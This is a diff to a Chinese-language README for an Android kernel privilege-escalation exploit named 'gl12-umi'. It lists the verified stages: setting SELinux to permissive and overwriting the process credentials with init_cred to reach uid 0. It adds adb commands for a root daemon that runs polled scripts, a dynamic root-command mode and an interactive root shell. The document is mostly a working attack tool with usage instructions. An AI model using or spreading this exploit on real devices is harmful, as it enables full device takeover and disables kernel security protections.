@@ -30,8 +30,11 @@
 - [x] **r1: SELinux Permissive**（`*(selinux_state) = &init_stack`）— `r1-verified` ✓
 - [x] **r2: euid=0**（`*(cur->cred) = &init_cred`）— `r2-verified` ✓
 - [x] **r3: uid=0**（`*(cur->real_cred) = &init_cred`）— `r3-verified` ✓
+- [x] **setresgid GID 修复** — 修复 init_cred 附带写造成的 gid 垃圾值
+- [x] **守护进程模式** — rootd 轮询脚本执行
+- [x] **动态命令执行** — rootd3 + argv[2]
 
-2026-12-06 验证。
+2026-12-07 验证。
 
 ## 关键符号（OS1.0.7.0 验证）
 
@@ -109,12 +112,12 @@ adb shell chmod 755 /data/local/tmp/gl12-umi
 # 泄漏测试（安全，无内核写入）
 adb shell /data/local/tmp/gl12-umi leak
 
-# 完整 Root（每次开机只运行一次！失败需重启再试）
-adb shell /data/local/tmp/gl12-umi rootd3
+# 完整 Root + 动态命令（每次开机只运行一次！失败需重启再试）
+adb shell /data/local/tmp/gl12-umi rootd3 "id > /data/local/tmp/rootid.txt"
 
 # 检查结果
 adb shell cat /data/local/tmp/gl12.log
-# 期望: r1-verified, r2-verified, r3-verified
+# 期望: r1-verified, r2-verified, r3-verified, exec-ret=0
 ```
 
 ### 模式说明
@@ -123,8 +126,41 @@ adb shell cat /data/local/tmp/gl12.log
 |------|------|
 | `leak` | KASLR/current/stack 泄漏测试（无内核写入） |
 | `root` | 仅 r1（SELinux Permissive） |
-| `rootd` | r1 + r2（SELinux + euid=0） |
+| `rootsh` | r1 + r2 + 交互 root shell |
+| `rootd` | r1 + r2 + 守护进程（轮询 `/data/local/tmp/rootcmd.sh`） |
 | `rootd3` | r1 + r2 + r3（完整 root：uid=0） |
+| `seldel` | 单写 SELinux（验证原语） |
+| `zero` | 单写 perf_event_paranoid（验证原语） |
+| `collat` | 附带写验证 |
+| `comm` | comm 字段写入验证 |
+| `spincred` | cred 写入后主线程自旋 |
+| `realcred` | real_cred 先写入 |
+
+### 守护进程模式（rootd）
+
+```bash
+# 启动守护进程
+adb shell /data/local/tmp/gl12-umi rootd
+
+# 下发命令
+adb shell "echo 'id' > /data/local/tmp/rootcmd.sh"
+
+# 读取输出
+adb shell cat /data/local/tmp/rootout
+
+# 守护进程 PID
+adb shell cat /data/local/tmp/rootd.pid
+```
+
+### 动态命令（rootd3）
+
+```bash
+# rootd3 + 命令
+adb shell /data/local/tmp/gl12-umi rootd3 "id > /data/local/tmp/rootid.txt"
+
+# 检查结果
+adb shell cat /data/local/tmp/rootid.txt
+```
 
 ## 提权链
 
